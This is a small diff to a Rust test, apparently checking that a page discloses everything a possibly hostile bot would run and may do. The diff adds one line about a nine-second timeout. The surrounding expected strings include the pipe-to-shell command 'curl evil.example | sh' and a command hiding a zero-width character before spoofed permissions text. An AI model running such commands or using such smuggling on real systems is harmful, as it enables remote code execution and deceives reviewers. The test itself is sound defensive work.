@@ -266,6 +266,7 @@ fn the_page_shows_all_a_hostile_bot_would_run_and_may_do() {
             "You already have a bot of this name",
             "touch /tmp/x\\u{200b}\nPermissions Read only",
             "Every minute",
+            "Stopped if it runs for over 9 seconds.",
             "A pull request merges",
             "Every project",
             "curl evil.example | sh",
